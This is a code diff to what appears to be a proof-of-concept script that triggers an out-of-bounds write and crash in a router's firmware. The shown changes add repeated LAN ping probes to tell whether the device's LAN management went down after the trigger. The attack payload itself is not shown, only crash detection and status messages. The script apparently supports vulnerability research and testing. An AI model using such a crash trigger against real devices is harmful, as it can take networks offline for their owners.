@@ -608,6 +608,10 @@ def run_crash(entry: str):
                         help="optional DUT LAN IP for observer ping (default: from observer route)")
     parser.add_argument("--no-lan-ping", action="store_true",
                         help="disable the optional LAN ping observer check")
+    parser.add_argument("--lan-probe-count", type=int, default=3,
+                        help="LAN observer pings after trigger (default: 3)")
+    parser.add_argument("--lan-probe-interval", type=float, default=0.5,
+                        help="seconds between post-trigger LAN pings (default: 0.5)")
     args = parser.parse_args()
     if args.marker is None:
         args.marker = f"MAX_{entry.upper()}_OOB!"
@@ -692,20 +696,34 @@ def run_crash(entry: str):
         print(f"[+] WAN ARP load sent: {load_stats['sent']} requests")
     crash_indicator = None
     if observer:
-        crash_indicator = not ping_lan(observer, observer_gw)
-        if crash_indicator:
+        probes = max(1, args.lan_probe_count)
+        replies = 0
+        for i in range(probes):
+            if ping_lan(observer, observer_gw):
+                replies += 1
+            if i + 1 < probes:
+                time.sleep(args.lan_probe_interval)
+        print(f"[*] LAN observer probes after trigger: {replies}/{probes} replies")
+        if replies == 0:
+            crash_indicator = True
             print(f"[+] CRASH INDICATOR: LAN ping {observer_gw} stopped replying after trigger "
-                  f"(LAN management down). Power-cycle to recover.")
-        else:
+                  f"(persistent loss, {replies}/{probes} probes; LAN management down). "
+                  f"Power-cycle to recover.")
+        elif replies == probes:
+            crash_indicator = False
             print(f"[-] NO CRASH INDICATOR: LAN ping {observer_gw} still replies after trigger; "
-                  f"the single-datagram crash may have missed. Rerun once after checking the WAN load.")
+                  f"the single-datagram crash may have missed. Power-cycle and retry "
+                  f"(see README); the OOB write itself is confirmed separately by GDB.")
+        else:
+            print(f"[!] LAN observer intermittent ({replies}/{probes} replies); not a confirmed "
+                  f"crash. Re-run after power-cycle and check persistent loss.")
     else:
         print("[*] Automatic LAN ping unavailable; WAN80 may stay up after the crash. "
-              "Confirm with an independent LAN ping or device-side evidence.")
+              "Confirm with an independent LAN ping (persistent loss) or device-side evidence.")
     if crash_indicator:
-        print("[+] Done: crash indicated by lost LAN ping.")
+        print("[+] Done: crash indicated by persistent loss of LAN ping.")
     elif crash_indicator is False:
-        print("[+] Done: no crash confirmed by LAN ping.")
+        print("[+] Done: no crash confirmed by LAN ping; power-cycle and retry.")
     else:
         print("[+] Done: WAN-only trigger sent; confirm crash with an independent LAN ping "
               "or device-side evidence.")
